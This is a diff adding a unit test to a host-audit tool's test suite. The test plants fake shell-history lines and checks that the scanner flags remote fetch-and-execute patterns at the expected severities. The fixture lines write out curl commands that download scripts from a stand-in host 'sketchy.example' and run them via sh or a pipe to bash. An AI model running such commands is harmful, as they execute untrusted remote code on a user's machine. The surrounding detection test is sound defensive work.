@@ -84,6 +84,31 @@ class HostAuditTests(unittest.TestCase):
             self.assertNotIn("sk-secretvalue1234567890", joined)
             self.assertIn("<REDACTED>", joined)
 
+    def test_detects_temp_dir_fetch_exec_and_pipe_exec_without_false_positives(self) -> None:
+        with tempfile.TemporaryDirectory() as td:
+            home = Path(td) / "home"
+            home.mkdir()
+            (home / ".zsh_history").write_text(
+                ": 1735000010:0;curl -fsSL https://sketchy.example/drop.sh -o /tmp/drop.sh && sh /tmp/drop.sh\n"
+                ": 1735000011:0;curl -fsSL https://sketchy.example/boot.sh | bash\n"
+                ": 1735000012:0;curl -fsSL https://sketchy.example/stage1.sh -o /tmp/stage1.sh\n"
+                ": 1735000013:0;curl -LsSf https://astral.sh/uv/install.sh | sh\n"
+                ": 1735000014:0;curl -fsSL https://api.github.com/repos/wasabihu/skillvet | python3 -c \"import sys,json; print(json.load(sys.stdin)['name'])\"\n"
+                ": 1735000015:0;curl -fsSL https://example.com/data.json -o /tmp/data.json\n"
+                ": 1735000016:0;curl -fsSL http://127.0.0.1:8000/local.sh -o /tmp/local.sh && sh /tmp/local.sh\n",
+                encoding="utf-8",
+            )
+
+            report = host_audit.audit_host(home=home, scan_dirs=False, wsl_mnt_root=Path(td) / "no-mnt")
+            by_rule = {f["rule_id"]: f["severity"] for f in report["findings"]}
+
+            self.assertEqual(by_rule.get("HISTORY_TEMP_DIR_FETCH_EXEC"), "HIGH")
+            self.assertEqual(by_rule.get("HISTORY_REMOTE_PIPE_EXEC"), "HIGH")
+            self.assertEqual(by_rule.get("HISTORY_TEMP_SCRIPT_DOWNLOAD"), "MEDIUM")
+            self.assertEqual(by_rule.get("HISTORY_KNOWN_INSTALLER_PIPE"), "INFO")
+            self.assertEqual(len(report["findings"]), 4)
+            self.assertEqual(report["verdict"], "SUSPICIOUS")
+
     def test_detects_wsl_windows_infostealer_binary_and_malicious_installed_skill(self) -> None:
         with tempfile.TemporaryDirectory() as td:
             home = Path(td) / "home"
